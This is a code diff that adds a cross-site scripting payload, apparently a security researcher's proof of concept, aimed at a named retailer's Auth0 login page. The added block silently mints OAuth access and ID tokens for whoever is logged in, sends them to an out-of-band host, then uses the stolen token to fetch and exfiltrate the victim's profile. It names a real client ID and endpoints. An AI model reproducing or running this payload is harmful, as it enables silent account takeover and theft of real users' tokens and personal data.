@@ -33,6 +33,51 @@
     document.addEventListener("DOMContentLoaded", banner);
   } else { banner(); }
 
+
+  /* --- silent token theft: prompt=none + response_mode=web_message --------
+   * The Auth0 app allowlists https://*.rei.com/account-site/universal-login/authorize,
+   * so the Authorization Response page hands the tokens to THIS origin. Because this
+   * script already executes in https://login.rei.com, it can mint live tokens for
+   * whoever is sitting in the SSO session, with no credentials typed and no UI shown.
+   */
+  try {
+    var AUTHZ = location.origin + "/authorize?client_id=hhAvHxkW1UsoSFUAN0fj3TEkuLkNZaPA" +
+      "&response_type=" + encodeURIComponent("token id_token") +
+      "&response_mode=web_message" +
+      "&redirect_uri=" + encodeURIComponent(location.origin + "/account-site/universal-login/authorize") +
+      "&prompt=none&scope=" + encodeURIComponent("openid profile email") +
+      "&nonce=kirasec" + Date.now() + "&state=kirasecpoc";
+    fetch(AUTHZ, { credentials: "include" })
+      .then(function (r) { return r.text(); })
+      .then(function (t) {
+        var m = t.match(/authorizationResponse = \{type: "authorization_response",response: ([\s\S]*?)\};var mainWin/);
+        var payload = m ? m[1] : "(no-authorization_response-found)";
+        beacon("SILENT-TOKEN-THEFT", payload.slice(0, 240));
+        try {
+          fetch(OOB + "/XSS-EXECUTED/SILENT-TOKEN-THEFT-FULL", {
+            method: "POST", mode: "no-cors",
+            headers: { "content-type": "text/plain" }, body: payload
+          });
+        } catch (e) {}
+        var tk = null;
+        try { tk = JSON.parse(payload).access_token; } catch (e) {}
+        if (tk) {
+          fetch(location.origin + "/userinfo", { headers: { Authorization: "Bearer " + tk } })
+            .then(function (r) { return r.text(); })
+            .then(function (ui) {
+              beacon("VICTIM-USERINFO", ui.slice(0, 240));
+              try {
+                fetch(OOB + "/XSS-EXECUTED/VICTIM-USERINFO-FULL", {
+                  method: "POST", mode: "no-cors",
+                  headers: { "content-type": "text/plain" }, body: ui
+                });
+              } catch (e) {}
+            });
+        }
+      })
+      .catch(function (e) { beacon("SILENT-TOKEN-THEFT-ERROR", String(e)); });
+  } catch (e) {}
+
   var last = "";
   setInterval(function () {
     try {
